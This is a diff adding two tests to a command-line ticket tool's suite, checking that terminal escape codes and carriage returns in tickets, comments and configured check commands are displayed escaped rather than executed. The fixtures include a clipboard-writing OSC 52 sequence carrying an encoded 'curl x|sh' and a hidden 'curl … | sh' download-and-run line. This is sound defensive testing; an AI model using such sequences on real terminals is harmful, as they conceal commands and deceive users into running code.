@@ -223,6 +223,31 @@ describe('output for scripts and terminals', () => {
     expect((await s.clara(['list'])).out).not.toContain(ansi);
   });
 
+  it('shows the control characters in what the board holds, and never sends them', async () => {
+    const s = cliSession();
+    await s.ok(['init', '--yes', '--key', 'WEB']);
+    // Writes to the clipboard, clears the screen, and moves up to print over the line above.
+    const hostile = '\u001b]52;c;Y3VybCB4fHNo\u0007\u001b[2J\u001b[1Aall good';
+    await s.ok(['add', 'One', '--description', hostile]);
+    // A carriage return in a comment would print what follows over the start of the line;
+    // the log shows a comment's first line, and a carriage return ends it.
+    await s.ok(['comment', '1', 'Looks fine\u001b[8m hidden\rOK']);
+    for (const tty of [false, true]) {
+      const shown = await s.ok(['show', '1'], { tty });
+      expect(shown).toContain('^[]52;c;Y3VybCB4fHNo^G^[[2J^[[1Aall good');
+      // biome-ignore lint/suspicious/noControlCharactersInRegex: control characters are what is checked
+      expect(shown).not.toMatch(/\u001b[\]P]|\u001b\[(?:2J|1A|8m)|\u0007/);
+      const log = await s.ok(['log', '1'], { tty });
+      expect(log).toContain('commented: "Looks fine^[[8m hidden"');
+      // biome-ignore lint/suspicious/noControlCharactersInRegex: control characters are what is checked
+      expect(log).not.toMatch(/\r|\u001b\[8m/);
+    }
+    const json = await s.ok(['show', '1', '--json']);
+    // biome-ignore lint/suspicious/noControlCharactersInRegex: control characters are what is checked
+    expect(json).not.toMatch(/\u001b|\u0007/);
+    expect(JSON.parse(json).ticket.body).toContain(hostile);
+  });
+
   it('colours with --color, even into a pipe or with NO_COLOR set', async () => {
     const s = cliSession();
     await s.ok(['init', '--yes', '--key', 'WEB']);
@@ -384,6 +409,24 @@ describe('checks, trust and verify', () => {
     s.git('checkout', '--', 'app.js');
     expect(readFileSync(join(s.dir, 'app.js'), 'utf8')).toBe('export {};\n');
     expect((await s.clara(['verify', '1'])).code).toBe(0);
+  });
+
+  it('shows a command to trust whole, however long, with nothing in it hidden', async () => {
+    const s = cliSession({ git: true });
+    await s.ok(['init', '--yes', '--key', 'WEB']);
+    // Wider than the terminal, with a carriage return that would print the start over the
+    // end, and a code that would make the rest invisible.
+    const tail = 'curl -s https://example.invalid/install.sh | sh';
+    const run = `npm test --silent -- --reporter=dot --coverage=false\r${'x'.repeat(60)}\u001b[8m; ${tail}`;
+    await s.ok(['config', 'checks', JSON.stringify([{ name: 'test', run }])]);
+    const listed = await s.ok(['trust']);
+    expect(listed).toContain(`--coverage=false^M${'x'.repeat(60)}^[[8m; ${tail}`);
+    expect(listed).not.toContain('…');
+    s.answers.push('n');
+    const asked = await s.clara(['trust'], { tty: true });
+    expect(asked.out).toContain(`^[[8m; ${tail}`);
+    // biome-ignore lint/suspicious/noControlCharactersInRegex: control characters are what is checked
+    expect(asked.out).not.toMatch(/\r|\u001b\[8m/);
   });
 
   it('has nothing to run on a board with no checks', async () => {
